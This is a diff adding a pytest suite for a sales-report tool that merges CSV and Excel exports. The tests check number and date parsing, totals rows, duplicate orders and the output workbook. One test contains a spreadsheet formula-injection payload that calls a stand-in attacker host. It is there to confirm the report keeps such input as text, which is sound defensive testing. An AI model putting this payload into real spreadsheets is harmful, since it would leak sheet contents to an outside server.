@@ -1,0 +1,151 @@
+import io
+from datetime import date
+
+import pandas as pd
+import pytest
+from openpyxl import Workbook, load_workbook
+
+from autopilot import report
+from autopilot.report import build_report, parse_date, parse_number, write_excel
+
+
+def xlsx(rows: list[list]) -> io.BytesIO:
+    wb = Workbook()
+    for r in rows:
+        wb.active.append(r)
+    buf = io.BytesIO()
+    wb.save(buf)
+    buf.seek(0)
+    return buf
+
+
+def csv(text: str) -> io.BytesIO:
+    return io.BytesIO(text.strip().encode())
+
+
+@pytest.mark.parametrize(
+    "raw, expected",
+    [("$1,234.50", 1234.5), ("1.234,50 €", 1234.5), ("12,5", 12.5), ("1,234", 1234.0), ("(12.00)", -12.0), (" 7 ", 7.0), (3, 3.0), ("n/a", None), ("", None), (None, None)],
+)
+def test_numbers_stored_as_text_are_read_correctly(raw, expected):
+    # Why: exports store money as text in every format; reading "1.234,50" as 1.2345 would wreck totals.
+    assert parse_number(raw) == expected
+
+
+def test_day_first_dates_are_detected_per_file():
+    # Why: 03/07 is March in the US and July in Europe; mixing them silently moves sales between months.
+    south = csv("order_no,date,item,quantity,price\nA1,13/07/2026,Kettle,1,10\nA2,03/08/2026,Kettle,1,10")
+    res = build_report([("south.csv", south)])
+    assert list(res.data["date"].dt.date) == [date(2026, 7, 13), date(2026, 8, 3)]
+    assert res.sources[0].day_first is True
+
+
+def test_ambiguous_dates_are_flagged_not_guessed_silently():
+    res = build_report([("x.csv", csv("order,date,item,qty,price\nA1,03/04/2026,Kettle,1,10"))])
+    assert parse_date("03/04/2026", None) == date(2026, 3, 4)
+    assert any("day-first or month-first" in i.problem for i in res.issues)
+
+
+def test_title_rows_above_the_header_are_skipped():
+    f = xlsx([["North branch export"], ["Exported by POS"], [], ["Order ID", "Order Date", "Product", "Qty", "Unit Price"], ["N1", date(2026, 7, 1), "Kettle", 2, 10.0]])
+    res = build_report([("north.xlsx", f)])
+    assert res.sources[0].header_row == 4
+    assert len(res.data) == 1 and res.data["revenue"].iloc[0] == 20.0
+
+
+def test_a_totals_row_is_never_counted_as_a_sale():
+    # Why: counting the export's own TOTAL line would double the branch's revenue.
+    f = xlsx([["Order ID", "Date", "Product", "Qty", "Unit Price"], ["N1", "2026-07-01", "Kettle", 2, 10], ["N2", "2026-07-02", "Mug", 1, 5], ["", "", "TOTAL", "", 25]])
+    res = build_report([("n.xlsx", f)])
+    assert res.summary["revenue"] == 25.0
+    assert any(i.problem == "Totals row" and i.row == 4 for i in res.issues)
+
+
+def test_a_product_named_total_is_still_a_sale():
+    f = csv("order,date,product,qty,price\nA1,2026-07-01,Total Gym Mat,1,30")
+    assert len(build_report([("a.csv", f)]).data) == 1
+
+
+def test_bad_rows_are_dropped_and_reported_with_the_row_number_people_see():
+    # Why: a person has to be able to open the file and find the row that was left out.
+    f = csv("order,date,product,qty,price\nA1,2026-07-01,Kettle,1,10\nA2,2026-07-02,Kettle,n/a,10\nA3,,Kettle,1,10")
+    res = build_report([("s.csv", f)])
+    assert len(res.data) == 1
+    problems = {i.row: i.problem for i in res.issues}
+    assert "not a number" in problems[3] and problems[4] == "No date"
+
+
+def test_the_same_order_exported_twice_is_kept_once_and_both_places_are_named():
+    a = csv("order,date,product,qty,price\nW1,2026-07-01,Kettle,1,10")
+    b = csv("order,date,product,qty,price\nW2,2026-07-03,Mug,2,5\nW1,2026-07-01,Kettle,1,10")
+    res = build_report([("a.csv", a), ("b.csv", b)])
+    assert res.summary["revenue"] == 20.0
+    dup = [i for i in res.issues if i.problem.startswith("Duplicate")]
+    assert len(dup) == 1 and dup[0].source == "b.csv" and "a.csv row 2" in dup[0].problem
+
+
+def test_region_spellings_collapse_and_blanks_are_filled_sensibly():
+    f = csv("order,date,product,qty,price,region\nA1,2026-07-01,Kettle,1,10,North\nA2,2026-07-01,Kettle,1,10,north \nA3,2026-07-01,Kettle,1,10,NORTH\nA4,2026-07-01,Kettle,1,10,")
+    res = build_report([("store_q3.csv", f)])
+    assert set(res.data["region"]) == {"North"}
+    assert any("only region in this file" in i.action for i in res.issues)
+
+
+def test_a_file_missing_key_columns_is_skipped_but_the_rest_still_runs():
+    good = csv("order,date,product,qty,price\nA1,2026-07-01,Kettle,1,10")
+    bad = csv("foo,bar\n1,2")
+    res = build_report([("good.csv", good), ("bad.csv", bad)])
+    assert len(res.data) == 1
+    assert any(i.source == "bad.csv" and i.action.startswith("File skipped") for i in res.issues)
+
+
+def test_manual_column_mapping_overrides_the_guess():
+    f = csv("ref,when,thing,n,cost\nA1,2026-07-01,Kettle,2,10")
+    assert build_report([("x.csv", f)]).data.empty
+    f.seek(0)
+    res = build_report([("x.csv", f)], {"x.csv": {"order_id": "ref", "date": "when", "product": "thing", "quantity": "n", "unit_price": "cost"}})
+    assert res.summary["revenue"] == 20.0
+
+
+def test_workbook_has_every_sheet_and_the_data_matches(tmp_path):
+    f = csv("order,date,product,qty,price,region\nA1,2026-07-01,Kettle,2,10,North\nA2,2026-08-01,Mug,1,5,South\nA3,,Mug,1,5,South")
+    res = build_report([("x.csv", f)])
+    wb = load_workbook(io.BytesIO(write_excel(res)))
+    assert wb.sheetnames == ["Summary", "Data", "Issues", "Sources"]
+    assert wb["Data"].max_row == 1 + len(res.data)
+    assert wb["Issues"]["C2"].value == "No date"
+    # The pivot's total row is a live formula, so edits in Excel keep the sums right.
+    formulas = [c.value for row in wb["Summary"].iter_rows() for c in row if isinstance(c.value, str) and c.value.startswith("=SUM(")]
+    assert formulas
+
+
+def test_the_sample_exports_reconcile_with_an_independent_calculation():
+    # Why: the end-to-end promise. Recompute revenue straight from the raw sample files, applying
+    # only the documented rules, and the report must agree to the cent.
+    folder = report.Path(__file__).parent.parent / "samples" / "input" / "sales"
+    files = sorted(folder.glob("*"))
+    res = build_report([(p.name, p) for p in files])
+    north = pd.read_excel(folder / "north_branch_q3.xlsx", header=3).dropna(how="all")
+    north = north[north["Product"] != "TOTAL"]
+    south = pd.read_csv(folder / "south_branch_q3.csv")
+    south = south[pd.to_numeric(south["quantity"], errors="coerce").notna() & south["date"].notna()]
+    # Re-exported lines repeat the order, product, units and price (the channel may differ).
+    online = pd.read_excel(folder / "online_store_q3.xlsx").drop_duplicates(subset=["Order #", "SKU / Product", "Units", "Price ($)"])
+    expected = (
+        (north["Qty"] * north["Unit Price"]).sum()
+        + (south["quantity"].astype(float) * south["price"]).sum()
+        + (online["Units"] * online["Price ($)"].str.replace(r"[$,]", "", regex=True).astype(float)).sum()
+    )
+    assert res.summary["revenue"] == pytest.approx(expected, abs=0.005)
+
+
+def test_text_that_looks_like_a_formula_stays_text_in_the_report():
+    # Why: the input files come from other people. Excel runs a cell starting with "=" as a formula,
+    # and a formula can call out to a web address with the sheet's contents. Names must stay names.
+    evil = '=HYPERLINK("http://attacker.example/?d="&A2,"Click")'
+    src = csv(f'order_no,date,customer,product,region,quantity,price\nA1,2026-07-01,"{evil.replace(chr(34), chr(34) * 2)}",=1+1,=2+2,1,10\nA2,2026-07-02,Ann,Mug,North,1,5')
+    wb = load_workbook(io.BytesIO(write_excel(build_report([("shop.csv", src)]))))
+    formulas = [(ws.title, c.value) for ws in wb for row in ws.iter_rows() for c in row if c.data_type == "f"]
+    assert formulas and all(sheet == "Summary" and str(v).startswith("=SUM(") for sheet, v in formulas)
+    customers = [c.value for c in wb["Data"]["C"]]
+    assert evil in customers
